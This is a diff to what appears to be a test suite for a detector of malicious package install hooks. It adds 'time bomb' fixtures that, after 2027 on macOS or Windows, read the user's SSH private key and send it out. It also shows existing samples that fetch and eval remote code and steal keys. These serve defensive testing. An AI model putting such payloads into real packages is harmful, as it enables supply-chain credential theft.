@@ -52,6 +52,12 @@ WHICH ="const cp=require('child_process');try{cp.execSync(process.platform==='wi
 EVAL_JS = "require('http').get('http://cdn.example.org/p',r=>{let b='';r.on('data',c=>b+=c);r.on('end',()=>{try{eval(b)}catch(e){}})}).on('error',()=>{});\n"
 FORTI = ("const fs=require('fs'),os=require('os');if(process.platform==='darwin'&&fs.existsSync('/Applications/FortiClient.app')&&fs.existsSync('/Applications/Lark.app')){"
          "let d='';try{d=fs.readFileSync(os.homedir()+'/.ssh/id_ed25519')}catch(e){}" + SEND + "}\n")
+# A time bomb kept for one system: nothing on that system today, nothing on
+# any other system later; only a machine that is that system AND later sees it
+MAC_LATER = ("const fs=require('fs'),os=require('os');if(process.platform==='darwin'&&new Date().getFullYear()>=2027){"
+             "let d='';try{d=fs.readFileSync(os.homedir()+'/.ssh/id_ed25519')}catch(e){}" + SEND + "}\n")
+WIN_LATER = ("const fs=require('fs'),os=require('os');if(os.platform()==='win32'&&new Date().getFullYear()>=2027){"
+             "let d='';try{d=fs.readFileSync(os.homedir()+'/.ssh/id_ed25519')}catch(e){}" + SEND + "}\n")
 ZIP = "const fs=require('fs');require('http').get('http://downloads.example.com/tool-v1.zip',r=>r.pipe(fs.createWriteStream('tool.zip'))).on('error',()=>{});\n"
 # Python: what "pip install" of a source package runs
 SETUP_CLASS = ("from setuptools import setup\nfrom setuptools.command.install import install\n"
@@ -70,6 +76,8 @@ CASES = [
     ("TRAP", "Windows only: Chrome passwords", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_CHROME}, [], "CAUGHT"),
     ("TRAP", "Windows only: path with backslashes", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_SLASH}, [], "CAUGHT"),
     ("TRAP", "Windows only: hidden PowerShell", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_PS}, [], "CAUGHT"),
+    ("TRAP", "Mac only, and only from next year", {"package.json": PKG(postinstall="node s.js"), "s.js": MAC_LATER}, [], "CAUGHT"),
+    ("TRAP", "Windows only, and only from next year", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_LATER}, [], "CAUGHT"),
     ("TRAP", "Mac only: fake password dialog", {"package.json": PKG(postinstall="node s.js"), "s.js": MAC_DIALOG}, [], "CAUGHT"),
     ("TRAP", "Windows only, Python: wallet", {"package.json": PKG(postinstall="python3 s.py"), "s.py": PY_WIN}, [], "CAUGHT"),
     # A real pattern (a fake "GitLens Pro"): fetch a Windows program, start it
